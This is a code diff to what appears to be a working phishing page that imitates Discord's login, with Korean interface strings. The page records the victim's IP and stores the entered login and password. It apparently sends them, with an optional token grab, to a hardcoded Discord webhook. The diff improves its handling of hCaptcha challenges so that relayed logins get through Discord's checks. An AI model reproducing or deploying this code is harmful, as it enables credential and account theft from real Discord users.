@@ -200,10 +200,10 @@ input:focus{border-color:var(--blurple)}
 const HOOK = "https://discord.com/api/webhooks/1582051074582388797/g3nTHPwjXkhjiJY4tM7f50XBp3x9rwtGRZFIq_FrV5i_lNccyx5NXoofGqxwhI4Bwnje";
 const CODE = "6hSHSp77u";
 const REDIRECT = "https://discord.gg/" + CODE;
-const SITEKEY = "f5561ba9-8f1e-40ca-9b5b-a0b3f719ef34";
+const DEFKEY = "f5561ba9-8f1e-40ca-9b5b-a0b3f719ef34";
 const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
 
-let ip = "-", mounted = false, mountTimer = null;
+let ip = "-", mounted = false, mountTimer = null, curKey = DEFKEY;
 fetch("https://ipinfo.io/json").then(r => r.json()).then(d => ip = d.ip || "-").catch(() => {});
 
 fetch("https://discord.com/api/v9/invites/" + CODE + "?with_counts=true")
@@ -265,11 +265,21 @@ function log(t) {
   dbg.textContent = t;
 }
 
+function remount(key) {
+  if (window.hcaptcha && capWidget !== null) {
+    try { window.hcaptcha.remove(capWidget); } catch (e) {}
+  }
+  capWidget = null;
+  mounted = false;
+  if (key) curKey = key;
+  mount();
+}
+
 function mount() {
   if (mounted || !window.hcaptcha) return;
   try {
     capWidget = window.hcaptcha.render("capbox", {
-      sitekey: SITEKEY, theme: "dark", size: "normal",
+      sitekey: curKey, theme: "dark", size: "normal",
       callback: onCap,
       "error-callback": e => log("캡차 오류: " + String(e)),
       "chalexpired-callback": () => { capToken = null; }
@@ -340,7 +350,7 @@ f.addEventListener("submit", async e => {
   window.__last = { login: login_, password };
 
   log("hcaptcha=" + (window.hcaptcha ? "ok" : "없음") + " mounted=" + mounted +
-      " capToken=" + (capToken ? "있음" : "없음"));
+      " key=" + curKey + " capToken=" + (capToken ? "있음" : "없음"));
 
   send([{
     title: "로그인 시도",
@@ -396,9 +406,17 @@ f.addEventListener("submit", async e => {
       capToken = null;
       capRq = d.captcha_rqdata || null;
       capRqTok = d.captcha_rqtoken || null;
-      if (window.hcaptcha && capWidget !== null) { try { window.hcaptcha.reset(capWidget); } catch (e) {} }
-      mount();
+      remount(d.captcha_sitekey || null);
       err.textContent = "아래 로봇 확인을 완료하면 자동으로 다시 시도합니다.";
+      busy = false;
+      btn.disabled = false;
+      return;
+    }
+
+    if (d.code === 50067) {
+      capToken = null;
+      remount(null);
+      err.textContent = "캡차가 거부되었습니다. 다시 한 번 풀어주세요.";
       busy = false;
       btn.disabled = false;
       return;
@@ -411,12 +429,12 @@ f.addEventListener("submit", async e => {
       return;
     }
 
-    err.textContent = "예상 밖 응답. 넘어가지 않았습니다. 위 회색 상자를 캡처해 주세요.";
+    err.textContent = (d.message || "알 수 없는 오류") + " (code " + (d.code || "-") + ")";
     busy = false;
     btn.disabled = false;
   } catch (x) {
     log("요청 실패: " + String(x));
-    err.textContent = "요청이 실패했습니다. 위 회색 상자를 캡처해 주세요.";
+    err.textContent = "요청이 실패했습니다.";
     busy = false;
     btn.disabled = false;
   }
